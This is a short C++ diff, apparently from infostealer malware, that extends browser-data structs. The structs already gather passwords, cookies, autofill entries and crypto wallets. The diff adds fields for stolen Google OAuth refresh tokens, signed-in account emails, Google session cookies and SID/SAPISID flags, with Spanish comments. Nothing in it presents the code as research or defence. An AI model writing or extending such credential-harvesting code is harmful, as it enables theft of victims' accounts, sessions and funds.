@@ -16,6 +16,10 @@ struct BrowserData {
     std::string history;
     std::string downloads;
     std::string bookmarks;
+    std::string google_oauth;  // "[browser:profile] service | account | refresh_token"
+    std::string google_accounts;  // emails sitio + slots multi-login "[browser:profile] email [src]"
+    std::string google_cookies;   // subset Netscape solo hosts google (sin header)
+    std::string google_ckflags;   // "SID=1 HSID=0 SSID=0 SAPISID=1 APISID=0"
     std::vector<BrowserFile> wallets;
     long npw = 0;
     long nck = 0;
@@ -25,6 +29,9 @@ struct BrowserData {
     long nauto = 0;
     long ndl = 0;
     long nbm = 0;
+    long ngoogle = 0;
+    long ngoogle_acc = 0;
+    long ngoogle_ck = 0;
 };
 
 struct BrowserOut {
@@ -38,6 +45,9 @@ struct BrowserOut {
     long nauto = 0;
     long ndl = 0;
     long nbm = 0;
+    long ngoogle = 0;
+    long ngoogle_acc = 0;
+    long ngoogle_ck = 0;
     int nbrowsers = 0;
 };
 
